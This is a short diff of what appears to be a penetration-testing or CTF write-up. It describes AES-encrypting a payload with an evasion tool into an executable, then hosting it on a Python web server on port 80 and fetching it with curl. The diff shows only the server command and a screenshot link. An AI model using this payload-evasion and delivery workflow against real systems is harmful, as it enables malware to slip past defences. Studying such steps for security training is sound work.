@@ -61,3 +61,12 @@ https://kairos-sec.com
 
 Then ill use the evader to AES encrypt the payload and make it into an exe
 
+```python
+❯❯❯ python3 -m http.server 80                                         
+Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
+```
+
+![](Pasted%20image%2020261217202617.png)
+
+First ill host the exe using a python web server, then fetch it using curl
+
